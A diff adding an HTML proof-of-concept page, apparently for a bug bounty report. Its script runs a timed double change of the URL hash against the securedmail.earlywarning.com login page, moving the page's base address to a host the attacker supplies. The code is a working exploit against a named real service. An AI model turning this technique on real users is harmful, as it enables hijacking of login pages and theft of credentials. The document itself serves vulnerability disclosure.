@@ -1,0 +1,17 @@
+<meta name="robots" content="noindex, nofollow">
+<!doctype html><meta charset="utf-8"><title>PoC: base address moved through the URL hash</title>
+<body style="font:17px sans-serif;margin:1em">
+<h2>Security test for the Early Warning bug bounty program</h2>
+<p>Shows that another website can move the base address of the phone login page on securedmail and securedemail.earlywarning.com. Type made-up values only.</p>
+<button id="op">Open login page</button> <button id="ca">Control: first change only</button> <button id="cb">Control: second change only</button> <button id="at">Both changes, 40 ms apart</button>
+<pre id="l" style="white-space:pre-wrap"></pre>
+<script>
+var Q=new URLSearchParams(location.hash.slice(1)),T=Q.get('t'),H=Q.get('h');
+if(!['securedmail','securedemail','securemail'].includes(T))T='securedmail';
+var U='https://'+T+'.earlywarning.com/securereader/login.jsf',B=U+'#\\\\'+H+'\\*',w;
+var W=new Worker(URL.createObjectURL(new Blob(['onmessage=function(e){setTimeout(function(){postMessage(0)},e.data)}'])));W.onmessage=second;
+function log(t){l.textContent+=new Date().toISOString().slice(11,23)+' '+t+'\n'}
+function first(){var A=U+'#/securereader/q7zk404'+Date.now();w.location=A;log('first change: '+A)}
+function second(){w.location=B;log('second change: '+B)}
+op.onclick=function(){w=window.open(U,'mail');log('opened '+U)};ca.onclick=first;cb.onclick=second;at.onclick=function(){first();W.postMessage(40)};
+</script>
